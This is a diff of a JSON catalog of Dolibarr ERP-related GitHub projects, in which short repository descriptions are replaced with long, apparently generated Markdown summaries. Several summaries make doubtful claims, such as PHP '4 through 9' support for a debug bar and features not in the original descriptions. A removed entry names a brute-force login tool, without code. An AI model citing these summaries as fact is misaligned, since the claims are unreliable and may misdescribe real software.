+      "avatar": "https://avatars.githubusercontent.com/u/1468823?u=f08efbf11960e24417f7de58fdf7a6e9299b31a6&v=4",
+      "desc": "A Laravel package that provides fluent access to Dolibarr REST API objects, allowing developers to query and manipulate entities such as invoices, contacts, products, and more directly from a Laravel application.",
+      "demo": null,
+      "repoUrl": "https://github.com/rycks/laravel-dolibarr",
+      "long1": "Access to your Dolibarr objects from Laravel app. Maintained by rycks on GitHub, where it has earned 7 stars from the community.",
+      "long2": "It's actively developed around dolibarr, laravel, laravel-package, and is a solid reference for anyone building with these tools.",
+      "descriptionMd": "# Introduction\nLaravel-Dolibarr is a PHP package that lets Laravel applications talk to Dolibarr’s REST API. It provides an expressive query builder for Dolibarr objects, allowing developers to retrieve and filter data such as contacts, invoices, products, and projects directly from their Laravel codebase.\n\nThe package is installed via Composer and configured with environment variables that store the Dolibarr server URI, user credentials, and API key. Once set up, a single line of code can fetch third-party records or any other supported object type.\n\n# Key Features\n- **Composer integration** – install with `composer require caprel/laravel-dolibarr`.\n- **Configurable via .env** – store Dolibarr credentials and server URL in environment variables.\n- **Laravel-style query builder** – use familiar methods like `where`, `limit`, `orderBy` to build requests:\n  ```php\n  $tp = new DolibarrThirdparties;\n  $res = $tp->where('nom', 'LIKE', '%CAP%')->get();\n  ```\n- **Support for all Dolibarr objects** – the package exposes classes for every core entity, including:\n  - Agendaevents, Bankaccounts, Boms\n  - Categories, CommonObject, Contacts\n  - Contracts, Documents, Expensereports\n  - Invoices, Mos, Orders\n  - Products, Projects, Proposals\n  - Shipments, Stockmovements, Supplierinvoices\n  - Supplierorders, Tasks, Thirdparties\n  - Users, Warehouses\n- **Command-line utilities** – run `php artisan dolibarr:search --help` to explore available commands.\n- **Demo application** – a starter app demonstrates how the package can be used in practice.\n\n# Use Cases\nDevelopers can integrate Dolibarr data into Laravel projects for:\n- **CRM dashboards** that display third-party contacts and their related invoices.\n- **Inventory management** by querying products, stock movements, and warehouses.\n- **Order processing systems** where orders, proposals, and shipments are fetched and displayed.\n- **Financial reporting** using invoices, supplier invoices, and expense reports.\n- **Project tracking** by retrieving projects, tasks, and associated documents.\n\nEach use case benefits from the package’s fluent interface, reducing boilerplate code needed to interact with Dolibarr’s REST endpoints.",
+      "stack": [
+        "PHP",
+        "Dolibarr",
+        "Laravel",
+        "Laravel Package",
+        "Dolibarr Erp"
+      ],
+      "updated": "3 years ago",
+      "pushedAt": "2024-05-02T06:48:27-06:00",
+      "license": "LGPL-3.0",
+      "langs": [
+        {
+          "name": "PHP",
+          "pct": 100,
+          "size": 0
+        }
+      ],
+      "versions": [
+        {
+          "url": "https://github.com/rycks/laravel-dolibarr/releases/tag/v1.0.6",
+          "name": "v1.0.6"
+        },
+        {
+          "url": "https://github.com/rycks/laravel-dolibarr/releases/tag/v1.0.5",
+          "name": "v1.0.5"
+        },
+        {
+          "url": "https://github.com/rycks/laravel-dolibarr/releases/tag/v1.0.4",
+          "name": "v1.0.4"
+        },
+        {
+          "url": "https://github.com/rycks/laravel-dolibarr/releases/tag/v1.0.3",
+          "name": "v1.0.3"
+        },
+        {
+          "url": "https://github.com/rycks/laravel-dolibarr/releases/tag/v1.0.2",
+          "name": "v1.0.2"
+        }
+      ],
+      "topics": [
+        "dolibarr",
+        "laravel",
+        "laravel-package",
+        "dolibarr-erp"
+      ],
+      "forks": 2,
+      "issues": 1,
+      "watchers": 1,
+      "addedAt": "2026-07-15T22:28:33.025070+00:00"
+    },
+    {
       "slug": "mask4greece",
       "name": "mask4greece",
       "fullName": "TechnickSysAid/mask4greece",
@@ -1496,12 +1368,12 @@
       "stars": 6,
       "author": "TechnickSysAid",
       "avatar": "https://avatars.githubusercontent.com/u/77590753?v=4",
-      "desc": "Ελληνικό Πρότυπο Τιμολογίου",
+      "desc": "Mask4Greece is a Dolibarr module that provides Greek invoice and document templates—including sales invoices, service invoices, receipts, credit notes, shipping notices and offers—ready for PDF generation.",
       "demo": null,
       "repoUrl": "https://github.com/TechnickSysAid/mask4greece",
       "long1": "Ελληνικό Πρότυπο Τιμολογίου. Maintained by TechnickSysAid on GitHub, where it has earned 6 stars from the community.",
       "long2": "It's actively developed around dolibarr, invoice-mask, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\nMask4Greece is a PHP-based invoice mask designed for the Greek market. It provides a set of PDF templates that comply with local invoicing regulations and can be deployed in any system that supports external modules. The package targets businesses needing standardized sales, service, retail, credit, shipping, or quotation documents in Greece.\n\n# Key Features\n- **Comprehensive template library** – Includes Moon invoice mask, sales invoices, service invoices, retail receipts, service receipts, credit notes, retail credit notes, shipping notices, and quotations.\n- **PDF generation** – Produces ready-to-print PDF files that meet Greek legal requirements.\n- **Easy deployment** – Installable as a zip file via the external module upload interface. Requires only configuration of custom directory paths in `conf.php`.\n- **GPL-3+ licensed** – Free to use, modify, and redistribute under the GNU General Public License v3 or later.\n- **Version compatibility** – Works with Dolibarr 18.x and newer; current release is 4.0.2 (updated 20/01/2024).\n\n# Ecosystem and Community\nMask4Greece integrates with the Dolibarr ecosystem through its external module deployment process. Documentation is available on GitHub, including a wiki that explains configuration steps and usage details. The project follows standard PHP practices and relies on the open-source license to encourage community contributions.\n\n# Use Cases\n- A Greek retail shop generating compliant sales receipts for customers.\n- A service provider issuing official invoices for consulting or maintenance work.\n- An e-commerce platform creating credit notes after returns or cancellations.\n- A logistics company producing shipping notices that meet regulatory standards.\n- A contractor preparing quotations for potential clients in Greece.",
       "stack": [
         "PHP",
         "Dolibarr",
@@ -1548,72 +1420,124 @@
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
     },
     {
-      "slug": "dolidev",
-      "name": "dolidev",
-      "fullName": "vold-lu/dolidev",
-      "category": "DevTools",
+      "slug": "saturne",
+      "name": "Saturne",
+      "fullName": "Evarisk/Saturne",
+      "category": "Libraries",
       "stars": 6,
-      "author": "vold-lu",
-      "avatar": "https://avatars.githubusercontent.com/u/97735576?v=4",
-      "desc": "Easily setup a local dev environment for Dolibarr.",
+      "author": "Evarisk",
+      "avatar": "https://avatars.githubusercontent.com/u/18550414?v=4",
+      "desc": "Saturne is a PHP framework module for Dolibarr ERP/CRM that provides Evarisk’s library of objects and functions, enabling developers to extend Dolibarr with custom features across Windows, macOS, and Linux.",
       "demo": null,
-      "repoUrl": "https://github.com/vold-lu/dolidev",
-      "long1": "Easily setup a local dev environment for Dolibarr. Maintained by vold-lu on GitHub, where it has earned 6 stars from the community.",
-      "long2": "It's actively developed around dolibarr, docker, docker-compose, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "repoUrl": "https://github.com/Evarisk/Saturne",
+      "long1": "FrameWork for Dolibarr. Maintained by Evarisk on GitHub, where it has earned 6 stars from the community.",
+      "long2": "It's actively developed around dolibarr, dolibarr-erp, framework, and is a solid reference for anyone building with these tools.",
+      "descriptionMd": "# Introduction\nSaturne is a PHP framework designed to extend Dolibarr ERP/CRM applications. It provides a library of objects and functions that help developers build custom modules for the Dolibarr platform. The framework targets users who need reusable code components within their Dolibarr installations, offering compatibility with Dolibarr 23.0.0 through 24.0.0 on Windows, macOS, and Linux environments.\n\n# Key Features\n- **Modular architecture**: Saturne supplies a set of PHP classes that can be integrated into new or existing Dolibarr modules.\n- **Cross-platform support**: Works on Windows, macOS, and Linux without modification.\n- **Easy installation**: Deploy via the Dolibarr “Deploy/Install external module” menu by uploading the ZIP archive, or clone directly into `dolibarr/htdocs/custom` with Git.\n- **Documentation and demos**: Official Wiki pages explain usage patterns; a live demo is available at demodoli.digirisk.com (demo/demo).\n- **Open-source licensing**: Released under GPLv3, allowing modification and redistribution.\n\n# Ecosystem and Community\nSaturne integrates directly into the Dolibarr ecosystem. It is listed as module number 436318 in the Dolibarr module registry and follows the Eldy Menu theme conventions. The project’s GitHub repository hosts an active issue tracker and a project board for open tasks. Community interaction occurs through the Dolibarr forum (dolibarr.fr) and via email support at technique@evarisk.com. Documentation is maintained on the official Wiki, providing step-by-step guides for installation and development. The framework supports both French and English translations, ensuring accessibility for a broad user base.",
       "stack": [
-        "Shell",
+        "PHP",
         "Dolibarr",
-        "Docker",
-        "Docker Compose",
-        "Developer Tools"
+        "Dolibarr Erp",
+        "Framework",
+        "Dolibarr Module"
       ],
-      "updated": "1 year ago",
-      "pushedAt": "2025-06-12T04:03:50-06:00",
+      "updated": "4 days ago",
+      "pushedAt": "2026-12-03T11:23:48-06:00",
       "license": "GPL-3.0",
       "langs": [
         {
-          "name": "Shell",
-          "pct": 81,
+          "name": "PHP",
+          "pct": 75,
           "size": 0
         },
         {
-          "name": "Dockerfile",
-          "pct": 19,
+          "name": "JavaScript",
+          "pct": 16,
+          "size": 0
+        },
+        {
+          "name": "SCSS",
+          "pct": 9,
           "size": 0
         }
       ],
       "versions": [
         {
-          "url": "https://github.com/vold-lu/dolidev/releases/tag/0.4.0",
-          "name": "0.4.0"
+          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.12.0",
+          "name": "23.12.0"
         },
         {
-          "url": "https://github.com/vold-lu/dolidev/releases/tag/0.3.0",
-          "name": "0.3.0"
+          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.11.0",
+          "name": "23.11.0"
         },
         {
-          "url": "https://github.com/vold-lu/dolidev/releases/tag/0.2.2",
-          "name": "0.2.2"
+          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.10.1",
+          "name": "23.10.1"
         },
         {
-          "url": "https://github.com/vold-lu/dolidev/releases/tag/0.2.1",
-          "name": "0.2.1"
+          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.10.0",
+          "name": "23.10.0"
         },
         {
-          "url": "https://github.com/vold-lu/dolidev/releases/tag/0.2.0",
-          "name": "0.2.0"
+          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.9.2",
+          "name": "23.9.2"
         }
       ],
       "topics": [
         "dolibarr",
-        "docker",
-        "docker-compose",
-        "developer-tools"
+        "dolibarr-erp",
+        "framework",
+        "dolibarr-module"
       ],
-      "forks": 2,
-      "issues": 4,
-      "watchers": 1,
+      "addedAt": "2026-09-12T02:22:13.559910+00:00"
+    },
+    {
+      "slug": "dolibarr-debugbar-module",
+      "name": "dolibarr-debugbar-module",
+      "fullName": "DolibarrLabs/dolibarr-debugbar-module",
+      "category": "Dashboards",
+      "stars": 6,
+      "author": "DolibarrLabs",
+      "avatar": "https://avatars.githubusercontent.com/u/73725470?v=4",
+      "desc": "DolibarrLabs/dolibarr-debugbar-module provides a debug toolbar for Dolibarr ERP/CRM, enabling developers to inspect variables, queries and performance metrics directly within the application interface.",
+      "demo": "https://www.dolistore.com/en/modules/996-Debug-bar.html",
+      "repoUrl": "https://github.com/DolibarrLabs/dolibarr-debugbar-module",
+      "long1": "Debug Bar module for Dolibarr ERP/CRM. Maintained by DolibarrLabs on GitHub, where it has earned 6 stars from the community.",
+      "long2": "It's actively developed around dolibarr, module, debugbar, and is a solid reference for anyone building with these tools.",
+      "descriptionMd": "# Introduction\ndolibarr-debugbar-module is a lightweight debugging toolbar designed for developers working on web applications that require quick insight into request handling and performance. The module adds a visible bar to the top of pages, displaying useful metrics such as execution time, memory usage, and database queries. It targets PHP developers who need an immediate visual aid while building or troubleshooting their projects.\n\n# Key Features\n- **Execution Time Tracking** – Shows how long each page request takes, helping identify slow operations.\n- **Memory Usage Display** – Provides real-time memory consumption data to spot leaks or inefficiencies.\n- **Database Query Overview** – Lists executed queries and counts, allowing developers to audit database interactions.\n- **Simple Activation** – Install by dropping the module ZIP into the root or custom directory, then unzip; the toolbar becomes available without additional configuration.\n- **Compatibility Range** – Supports PHP environments from version 4 through 9, ensuring broad applicability across legacy and modern stacks.\n- **Automatic Updates** – The module can be updated via order history links on the provider’s site, keeping the toolbar current with minimal effort.\n\nThe toolbar is intended for debugging during development; it does not alter application logic or performance in production environments.",
+      "stack": [
+        "PHP",
+        "Dolibarr",
+        "Module",
+        "Debugbar"
+      ],
+      "updated": "6 years ago",
+      "pushedAt": "2020-09-27T07:11:02-05:00",
+      "license": "MIT",
+      "langs": [
+        {
+          "name": "PHP",
+          "pct": 78,
+          "size": 0
+        },
+        {
+          "name": "JavaScript",
+          "pct": 16,
+          "size": 0
+        },
+        {
+          "name": "CSS",
+          "pct": 6,
+          "size": 0
+        }
+      ],
+      "versions": [],
+      "topics": [
+        "dolibarr",
+        "module",
+        "debugbar"
+      ],
+      "forks": 1,
+      "watchers": 3,
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
     },
     {
@@ -1624,12 +1548,12 @@
       "stars": 6,
       "author": "LaplancheMaxime",
       "avatar": "https://avatars.githubusercontent.com/u/43656574?u=db9c03be1ad706790760decb6576a80657efa8b8&v=4",
-      "desc": "Dolibarr-front-REACT is an application in ReactJS offering a customer space interface to your customers.",
+      "desc": "Dolibarr-front-REACT is a ReactJS application that provides a customer-portal interface for Dolibarr ERP/CRM users, enabling clients to access their data through the Dolibarr REST API.",
       "demo": null,
       "repoUrl": "https://github.com/LaplancheMaxime/Dolibarr-front-react",
       "long1": "Dolibarr-front-REACT is an application in ReactJS offering a customer space interface to your customers. Maintained by LaplancheMaxime on GitHub, where it has earned 6 stars from the community.",
       "long2": "It's actively developed around react, dolibarr, dolibarr-erp, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\n\nDolibarr-front-REACT is a ReactJS application that delivers a dedicated customer space interface for users of the Dolibarr ERP & CRM platform. Designed to work with Dolibarr versions 12.0.x and later, it consumes the Dolibarr REST API, allowing customers to view their orders, invoices, and other relevant data through a modern web front-end. The project is built in JavaScript and integrates the AdminLTE 3 theme for a clean, responsive layout.\n\n# Key Features\n\n- **ReactJS Architecture** – Utilises React components and hooks to create a dynamic, single-page experience that updates as API data changes.\n- **AdminLTE 3 Styling** – Implements the AdminLTE 3 dashboard template, providing a familiar admin interface with responsive cards, tables, and navigation menus.\n- **Dolibarr REST Integration** – Connects to Dolibarr’s REST endpoints; requires enabling the REST module in Dolibarr and configuring environment variables for API access.\n- **Customer-Centric Design** – Focuses on displaying customer-specific information such as orders, invoices, and product catalogues, making it easier for end users to manage their interactions with a company.\n- **Docker & Docker-Compose Ready** – Includes Dockerfiles and docker-compose configurations that allow quick deployment in containerised environments, simplifying setup for developers or hosting providers.\n- **Cross-Browser Compatibility** – Built with standard React practices to ensure consistent performance across major browsers (Chrome, Firefox, Edge, Safari).\n- **Maintainability Metrics** – SonarCloud badges indicate quality gate status, maintainability rating, and security rating, reflecting ongoing code quality checks.\n\nThese features combine to offer a lightweight yet functional customer portal that can be integrated into existing Dolibarr installations without modifying the core ERP system.",
       "stack": [
         "JavaScript",
         "React",
@@ -1683,169 +1607,6 @@
       "addedAt": "2026-07-15T22:28:33.025070+00:00"
     },
     {
-      "slug": "dolibarr-debugbar-module",
-      "name": "dolibarr-debugbar-module",
-      "fullName": "DolibarrLabs/dolibarr-debugbar-module",
-      "category": "Dashboards",
-      "stars": 6,
-      "author": "DolibarrLabs",
-      "avatar": "https://avatars.githubusercontent.com/u/73725470?v=4",
-      "desc": "Debug Bar module for Dolibarr ERP/CRM",
-      "demo": "https://www.dolistore.com/en/modules/996-Debug-bar.html",
-      "repoUrl": "https://github.com/DolibarrLabs/dolibarr-debugbar-module",
-      "long1": "Debug Bar module for Dolibarr ERP/CRM. Maintained by DolibarrLabs on GitHub, where it has earned 6 stars from the community.",
-      "long2": "It's actively developed around dolibarr, module, debugbar, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
-      "stack": [
-        "PHP",
-        "Dolibarr",
-        "Module",
-        "Debugbar"
-      ],
-      "updated": "6 years ago",
-      "pushedAt": "2020-09-27T07:11:02-05:00",
-      "license": "MIT",
-      "langs": [
-        {
-          "name": "PHP",
-          "pct": 78,
-          "size": 0
-        },
-        {
-          "name": "JavaScript",
-          "pct": 16,
-          "size": 0
-        },
-        {
-          "name": "CSS",
-          "pct": 6,
-          "size": 0
-        }
-      ],
-      "versions": [],
-      "topics": [
-        "dolibarr",
-        "module",
-        "debugbar"
-      ],
-      "forks": 1,
-      "watchers": 3,
-      "addedAt": "2026-07-15T22:28:33.025070+00:00"
-    },
-    {
-      "slug": "saturne",
-      "name": "Saturne",
-      "fullName": "Evarisk/Saturne",
-      "category": "Libraries",
-      "stars": 6,
-      "author": "Evarisk",
-      "avatar": "https://avatars.githubusercontent.com/u/18550414?v=4",
-      "desc": "FrameWork for Dolibarr",
-      "demo": null,
-      "repoUrl": "https://github.com/Evarisk/Saturne",
-      "long1": "FrameWork for Dolibarr. Maintained by Evarisk on GitHub, where it has earned 6 stars from the community.",
-      "long2": "It's actively developed around dolibarr, dolibarr-erp, framework, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
-      "stack": [
-        "PHP",
-        "Dolibarr",
-        "Dolibarr Erp",
-        "Framework",
-        "Dolibarr Module"
-      ],
-      "updated": "yesterday",
-      "pushedAt": "2026-12-03T11:23:48-06:00",
-      "license": "GPL-3.0",
-      "langs": [
-        {
-          "name": "PHP",
-          "pct": 75,
-          "size": 0
-        },
-        {
-          "name": "JavaScript",
-          "pct": 16,
-          "size": 0
-        },
-        {
-          "name": "SCSS",
-          "pct": 9,
-          "size": 0
-        }
-      ],
-      "versions": [
-        {
-          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.12.0",
-          "name": "23.12.0"
-        },
-        {
-          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.11.0",
-          "name": "23.11.0"
-        },
-        {
-          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.10.1",
-          "name": "23.10.1"
-        },
-        {
-          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.10.0",
-          "name": "23.10.0"
-        },
-        {
-          "url": "https://github.com/Evarisk/Saturne/releases/tag/23.9.2",
-          "name": "23.9.2"
-        }
-      ],
-      "topics": [
-        "dolibarr",
-        "dolibarr-erp",
-        "framework",
-        "dolibarr-module"
-      ],
-      "addedAt": "2026-09-12T02:22:13.559910+00:00"
-    },
-    {
-      "slug": "dolibrute",
-      "name": "DoliBrute",
-      "fullName": "BaadMaro/DoliBrute",
-      "category": "Dashboards",
-      "stars": 5,
-      "author": "BaadMaro",
-      "avatar": "https://avatars.githubusercontent.com/u/72421091?u=98c0992f1a12d0699835cbb4597ff7594c7e9cba&v=4",
-      "desc": "DoliBrute is a login brute force tool with captcha bypass for Dolibarr login page.",
-      "demo": null,
-      "repoUrl": "https://github.com/BaadMaro/DoliBrute",
-      "long1": "DoliBrute is a login brute force tool with captcha bypass for Dolibarr login page. Maintained by BaadMaro on GitHub, where it has earned 5 stars from the community.",
-      "long2": "It's actively developed around bruteforce, captcha-bypass, captcha-solver, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
-      "stack": [
-        "Python",
-        "Bruteforce",
-        "Captcha Bypass",
-        "Captcha Solver",
-        "Dolibarr"
-      ],
-      "updated": "4 years ago",
-      "pushedAt": "2022-08-06T21:52:40-05:00",
-      "license": "—",
-      "langs": [
-        {
-          "name": "Python",
-          "pct": 100,
-          "size": 0
-        }
-      ],
-      "versions": [],
-      "topics": [
-        "bruteforce",
-        "captcha-bypass",
-        "captcha-solver",
-        "dolibarr",
-        "dolibarr-erp"
-      ],
-      "watchers": 3,
-      "addedAt": "2026-07-15T22:28:33.025070+00:00"
-    },
-    {
       "slug": "dolibarr-module-easydocgenerator",
       "name": "dolibarr_module_easydocgenerator",
       "fullName": "frederic34/dolibarr_module_easydocgenerator",
@@ -1853,12 +1614,12 @@
       "stars": 5,
       "author": "frederic34",
       "avatar": "https://avatars.githubusercontent.com/u/3624836?v=4",
-      "desc": "A project worth exploring.",
+      "desc": "Easydocgenerator is a Dolibarr module that lets users design custom PDF documents using Twig HTML templates rendered to PDF by mPDF, injecting business data without PHP code.",
       "demo": null,
       "repoUrl": "https://github.com/frederic34/dolibarr_module_easydocgenerator",
       "long1": "A project worth exploring. Maintained by frederic34 on GitHub, where it has earned 5 stars from the community.",
       "long2": "It's actively developed around dolibarr, dolibarr-erp, pdf-generation, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\n\nEasydocgenerator is a PHP module that lets you design fully custom PDF documents using Twig HTML templates rendered to PDF by mPDF. It injects all your business data—company, customers, lines, contacts, photos—into the template without any PHP code. The module targets Dolibarr ERP CRM users who need flexible, brand-consistent invoices, orders, proposals, contracts and other document types.\n\n# Key Features\n\n- **Twig-based template editor** – Edit `.twig` files directly in the browser with syntax highlighting; browse, create, and modify templates for each document type.  \n- **mPDF rendering** – Convert HTML/CSS to PDF using mPDF, supporting standard tags and CSS styles described in the mPDF reference.  \n- **Full data injection** – All Dolibarr business data is available as Twig variables (`mysoc`, `object`, `thirdparty`, `lines`, etc.) without writing PHP.  \n- **Multiple document types** – Supports invoices, orders, proposals, contracts, shipments, expense reports, products, BOMs, stocks, and tickets; each type has its own template directory and constant for the path.  \n- **PDF customization options** – Set paper size, margins, header/footer heights, and enable developer mode to disable Twig cache and expose a debug dump.  \n- **Optional features** – Add ZATCA QR codes (Saudi Arabia), Swiss QR-Bill payment slips, bank account prompts on proposals/orders, and merge product PDFs into proposals.  \n- **File naming control** – Optionally append the template name to generated PDF filenames for easier identification.  \n- **Installation flexibility** – Deploy via ZIP from Dolistore or Git; activate in Dolibarr’s module manager.  \n- **Built-in example templates** – Ship with ready-to-use `.twig` files for each supported document type that can be copied and customized.\n\n# Use Cases\n\n- A small business creates branded invoices by editing an HTML template, then generates PDFs directly from Dolibarr.  \n- A sales team customizes proposals to include product brochures merged into the PDF using the “Select product PDFs” option.  \n- An accounting department adds a Swiss QR-Bill slip to invoices for local payment compliance.  \n- Developers enable developer mode during template creation to inspect all available data with the injected `debug` variable.",
       "stack": [
         "PHP",
         "Dolibarr",
@@ -1866,7 +1627,7 @@
         "Pdf Generation",
         "Template"
       ],
-      "updated": "2 days ago",
+      "updated": "5 days ago",
       "pushedAt": "2026-12-02T00:51:56-06:00",
       "license": "GPL-3.0",
       "langs": [
@@ -1907,12 +1668,12 @@
       "stars": 5,
       "author": "txuswashere",
       "avatar": "https://avatars.githubusercontent.com/u/48863796?u=3fd1b80f8b0cab1e40f0122ad17c0b5e4051a15c&v=4",
-      "desc": "CRM, Customer Relationship Management.",
+      "desc": "CRM is an open-source Customer Relationship Management system that centralizes contact data, automates sales and marketing workflows, tracks support tickets, generates analytics, and integrates with ERP, e-commerce, and social platforms.",
       "demo": null,
       "repoUrl": "https://github.com/txuswashere/CRM",
       "long1": "CRM, Customer Relationship Management. Maintained by txuswashere on GitHub, where it has earned 5 stars from the community.",
       "long2": "It's actively developed around crm, customer-relationship-management, dolibarr, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\n\nCRM is a Customer Relationship Management system designed to centralize client data, automate sales processes, and support marketing, service, and analytics functions. It targets businesses that need a unified platform for managing contacts, tracking opportunities, handling support tickets, and generating reports—all within a single application.\n\nThe project offers a comprehensive set of capabilities: contact management, sales automation, marketing tools, customer support workflows, reporting dashboards, project planning, channel integration, and process automation. These features enable teams to maintain consistent communication with prospects and customers while optimizing internal operations.\n\n# Key Features\n\n- **Contact Management** – Store and organize client information, including contact details, interaction history, preferences, and purchase behavior.\n- **Sales Automation** – Manage sales opportunities from lead capture through closing, track pipeline stages, forecast revenue, and generate quotations.\n- **Marketing Automation** – Create and segment campaigns, send email blasts, qualify leads, and measure campaign effectiveness.\n- **Customer Support & Ticketing** – Handle support cases, maintain knowledge bases, monitor incidents, and enforce service level agreements (SLAs).\n- **Analytics & Reporting** – Produce detailed reports, dashboards, and predictive insights to evaluate customer behavior, sales performance, and marketing ROI.\n- **Project Management** – Plan projects, assign tasks, collaborate with teams, and track deadlines within the CRM environment.\n- **Channel Integration** – Connect email, phone systems, social media, and live chat for a unified communication experience.\n- **Process Automation** – Automate repetitive administrative tasks such as email notifications, status updates, and data entry to improve efficiency.\n\nThese features are presented in the README’s description of the system’s capabilities and are supported by the project’s documentation. The CRM is positioned as an all-in-one solution for businesses seeking to enhance customer relationships through integrated tools and analytics.",
       "stack": [
         "Crm",
         "Customer Relationship Management",
@@ -1962,12 +1723,12 @@
       "stars": 5,
       "author": "disQutons",
       "avatar": "https://avatars.githubusercontent.com/u/182219140?v=4",
-      "desc": "Module Dolibarr pour le suivi des subventions, financements et paiements",
+      "desc": "Dolibarr module for tracking grants, funding sources, and payment flows within the ERP system. It integrates with Dolibarr’s core modules, allowing users to record grant agreements, monitor disbursements, and generate payment reports.",
       "demo": "https://www.disqutons.fr/",
       "repoUrl": "https://github.com/disQutons/dolibarr_module_subventions",
       "long1": "Module Dolibarr pour le suivi des subventions, financements et paiements. Maintained by disQutons on GitHub, where it has earned 5 stars from the community.",
       "long2": "It's actively developed around dolibarr, financement, module-builder, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\ndolibarr_module_subventions is a module designed to manage public subsidies and financial aid within an ERP/CRM environment. It provides tools for recording subsidy applications, tracking approval status, and generating reports on funding received. The module targets organizations that receive or distribute government grants, educational institutions, NGOs, or any entity that needs to maintain detailed records of financial assistance.\n\nThe core purpose of dolibarr_module_subventions is to streamline the administration of subsidies by offering a structured workflow for application submission, validation, and disbursement tracking. Users can create custom subsidy types, attach supporting documents, and set approval rules that match their internal policies or external regulatory requirements. The module also supports integration with payment gateways so that approved funds can be transferred directly through the system.\n\n# Key Features\n- **Subsidy Lifecycle Management** – Create, edit, and archive subsidy records with fields for applicant details, funding amounts, and eligibility criteria.\n- **Approval Workflow** – Define multi-step approval chains; notifications are sent to designated reviewers when a new application is submitted or when status changes occur.\n- **Document Handling** – Attach PDFs, contracts, or proof of payment to each subsidy entry, ensuring all documentation remains in one place.\n- **Customizable Subsidy Types** – Administrators can add new categories (e.g., educational grants, research funds) and specify required data fields for each type.\n- **Reporting & Export** – Generate summary reports by date range, applicant, or subsidy category; export data to CSV or PDF for audit purposes.\n- **Payment Integration** – Connect with external payment services to issue disbursements automatically once an application is approved.\n- **Audit Trail** – Every change to a subsidy record is logged, providing transparency and compliance support.\n\nThese features enable organizations to maintain accurate financial records, comply with funding regulations, and reduce manual paperwork associated with grant management.",
       "stack": [
         "PHP",
         "Dolibarr",
@@ -1975,7 +1736,7 @@
         "Module Builder",
         "Paiement"
       ],
-      "updated": "1 week ago",
+      "updated": "2 weeks ago",
       "pushedAt": "2026-11-25T09:39:30-06:00",
       "license": "GPL-3.0",
       "langs": [
@@ -2021,12 +1782,12 @@
       "stars": 5,
       "author": "agenium-scale",
       "avatar": "https://avatars.githubusercontent.com/u/451929?v=4",
-      "desc": "Agenium Scale IT & dev tools",
+      "desc": "NSTOOLS is a C++ toolkit used internally at Agenium Scale that provides a JSON parser, Markdown-to-HTML converter, file I/O utilities, a build system generator (Make, Ninja, NMake), SSH process spawner, Dolibarr module, Linux install scripts and a slowloris blocker.",
       "demo": null,
       "repoUrl": "https://github.com/agenium-scale/nstools",
       "long1": "Agenium Scale IT & dev tools. Maintained by agenium-scale on GitHub, where it has earned 5 stars from the community.",
       "long2": "It's actively developed around json, markdown, markdown-to-html, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
+      "descriptionMd": "# Introduction\n\nNSTOOLS is a collection of development utilities written in C++ that supports both Linux and Windows environments. It bundles a lightweight JSON parser with a SAX API, a Markdown-to-HTML converter, file I/O helpers that expose `FILE*` semantics, and several non-standard C++ utility functions available before C++17. The library is exposed through a single header ``, making it easy to integrate into existing projects without additional dependencies.\n\nThe toolkit also includes a cross-platform build system generator called **nsconfig** that can produce POSIX Makefiles, GNU Makefiles, Microsoft NMake files, or Ninja build scripts. A small SSH helper spawns resilient processes over remote connections, and a dedicated program blocks Slowloris attacks. Additionally, a Dolibarr module generates workload reports, illustrating the library’s versatility in both system-level tooling and application extensions.\n\n# Key Features\n\n- **C++ Library (`ns2`)**  \n  - JSON parser with SAX interface for streaming parsing.  \n  - Markdown to HTML conversion via `compile_markdown`, supporting custom link and macro callbacks.  \n  - File I/O wrappers (`ifile_t`/`ofile_t`) that report errors through `ns2::file_error_t`.  \n  - Utility functions not yet standard in C++ until C++17, simplifying common tasks.\n\n- **Build System Generator (`nsconfig`)**  \n  - Generates build files for multiple systems: POSIX Makefiles, GNU Makefiles, Microsoft NMake, and Ninja (default).  \n  - Supports cross-compilation by specifying compiler suites such as GCC, MSVC, LLVM, Emscripten, or CUDA.  \n  - Allows custom compiler paths, versions, and architectures via `-comp` options.  \n  - Provides verbose mode (`-v`) for debugging configuration steps.\n\n- **SSH Process Spawner**  \n  - Small C utility that launches processes on remote hosts with resilience to network interruptions.\n\n- **Slowloris Defense Tool**  \n  - Standalone program designed to mitigate Slowloris denial-of-service attacks by monitoring and closing suspicious connections.\n\n- **Dolibarr Integration**  \n  - Module generates workload reports within the Dolibarr ERP/CRM system, demonstrating compatibility with enterprise applications.\n\nThese components are packaged together in a single repository, enabling developers to adopt a unified set of tools for parsing, conversion, build automation, remote execution, and security hardening.",
       "stack": [
         "C++",
         "Json",
@@ -2100,12 +1861,12 @@
       "stars": 5,
       "author": "sismics",
       "avatar": "https://avatars.githubusercontent.com/u/4084170?v=4",
-      "desc": "This plugin adds Dolibarr API support to Play! Framework 1 applications.",
+      "desc": "The play-dolibarr plugin extends Play! Framework 1 applications by providing a Java client for Dolibarr’s REST API, enabling easy configuration of endpoints and keys while supporting mock mode for development.",
       "demo": null,
       "repoUrl": "https://github.com/sismics/play-dolibarr",
       "long1": "This plugin adds Dolibarr API support to Play! Framework 1 applications. Maintained by sismics on GitHub, where it has earned 5 stars from the community.",
       "long2": "It's actively developed around play, play-framework, api, and is a solid reference for anyone building with these tools.",
-      "descriptionMd": "",
